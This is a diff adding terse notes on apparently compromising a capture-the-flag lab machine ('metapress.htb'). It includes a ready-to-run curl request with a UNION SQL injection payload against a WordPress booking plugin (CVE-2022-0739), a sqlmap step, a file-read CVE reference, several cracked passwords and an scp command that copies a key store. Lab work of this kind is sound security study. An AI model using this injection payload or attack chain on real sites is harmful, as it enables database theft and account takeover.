@@ -1,0 +1,26 @@
+wpscan --> CVE-2022-0739
+_wpnonce: f26ed88649
+
+curl -i 'https://example.com/wp-admin/admin-ajax.php' --data 'action=bookingpress_front_get_category_services&_wpnonce=f26ed88649&category_id=33&total_service=-7502) UNION ALL SELECT @@version,@@version_comment,@@version_compile_os,1,2,3,4,5,6-- -'
+
+--> sqlmap
+manager:partylikearockstar
+- wp-login
+--> CVE-2021-29447
+
+DB: blog
+DB-User: blog
+DB-Pass: 635Aq@TdqrCwXFUZ
+
+FTP-User: metapress.htb
+FTP-Pass: 9NYS_ii@Fyl_p5M2NvJ
+- file: send_email.php
+
+user: jnelson
+pass: Cb4_JmWM8zUZWMu@Ys
+
+--> keys:
+$scp jnelson@10.10.11.186:.passpie/.keys key
+
+user: root
+pass: p7qfAZt4_A1xo_0x
